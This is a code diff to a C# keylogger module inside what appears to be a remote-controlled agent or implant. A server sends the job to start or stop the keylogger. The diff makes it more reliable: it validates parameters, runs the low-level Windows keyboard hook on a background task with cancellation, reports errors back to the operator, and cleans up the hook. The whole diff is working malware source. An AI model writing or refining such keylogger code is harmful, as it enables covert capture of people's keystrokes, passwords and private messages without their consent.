@@ -48,7 +48,13 @@ namespace Agent
         public async Task Execute(ServerJob job)
         {
             Dictionary<string, string> args = Misc.ConvertJsonStringToDict(job.task.parameters);
-            if (args["action"].ToLower() == "stop")
+            if (!args.TryGetValue("action", out var action) || string.IsNullOrWhiteSpace(action))
+            {
+                messageManager.WriteLine("Missing required 'action' parameter.", job.task.id, true, "error");
+                return;
+            }
+
+            if (action.Equals("stop", StringComparison.OrdinalIgnoreCase))
             {
                 if (this.isRunning)
                 {
@@ -63,10 +69,13 @@ namespace Agent
                 return;
             }
 
-            if(!this.isRunning)
+            if (!this.isRunning)
             {
+                cts?.Dispose();
                 cts = new CancellationTokenSource();
-                StartKeylogger(job.task.id);
+                this.isRunning = true;
+                var token = cts.Token;
+                _ = Task.Run(() => StartKeylogger(job.task.id, token));
                 messageManager.WriteLine("Keylogger started.", job.task.id, true);
             }
             else
@@ -74,33 +83,59 @@ namespace Agent
                 messageManager.WriteLine("Already running", job.task.id, true);
             }
         }
-        public bool StartKeylogger(string task_id)
+        public bool StartKeylogger(string task_id) => StartKeylogger(task_id, cts.Token);
+
+        private bool StartKeylogger(string task_id, CancellationToken cancellationToken)
         {
             this.isRunning = true;
             this.task_id = task_id;
             this.OnKbHappened += Kl_OnKbHappened;
+            IntPtr hook = IntPtr.Zero;
+            Native.HookProc? callback = null;
             try
             {
-                Native.HookProc callback = CallbackFunction;
-                var module = Process.GetCurrentProcess().MainModule.ModuleName;
+                callback = CallbackFunction;
+                using var currentProcess = Process.GetCurrentProcess();
+                var module = currentProcess.MainModule?.ModuleName;
+                if (string.IsNullOrEmpty(module))
+                {
+                    messageManager.WriteLine("Failed to resolve main module name.", task_id, true, "error");
+                    return false;
+                }
+
                 var moduleHandle = Native.GetModuleHandle(module);
-                var hook = Native.SetWindowsHookEx(Native.HookType.WH_KEYBOARD_LL, callback, moduleHandle, 0);
-                while (!cts.Token.IsCancellationRequested)
+                hook = Native.SetWindowsHookEx(Native.HookType.WH_KEYBOARD_LL, callback, moduleHandle, 0);
+                if (hook == IntPtr.Zero)
+                {
+                    messageManager.WriteLine($"Failed to set hook (Win32 error: {Marshal.GetLastWin32Error()}).", task_id, true, "error");
+                    return false;
+                }
+
+                while (!cancellationToken.IsCancellationRequested)
                 {
                     Native.PeekMessage(IntPtr.Zero, IntPtr.Zero, 0x100, 0x109, 0);
                     Thread.Sleep(5);
                 }
 
-                Native.UnhookWindowsHookEx(hook);
+                GC.KeepAlive(callback);
 
                 messageManager.WriteLine("Finished executing.", task_id, true);
             }
             catch (Exception ex)
             {
-                messageManager.WriteLine(ex.ToString(), task_id, true);
+                messageManager.WriteLine(ex.ToString(), task_id, true, "error");
                 return false;
             }
-
+            finally
+            {
+                if (hook != IntPtr.Zero)
+                {
+                    Native.UnhookWindowsHookEx(hook);
+                }
+                GC.KeepAlive(callback);
+                this.OnKbHappened -= Kl_OnKbHappened;
+                this.isRunning = false;
+            }
 
             return true;
         }
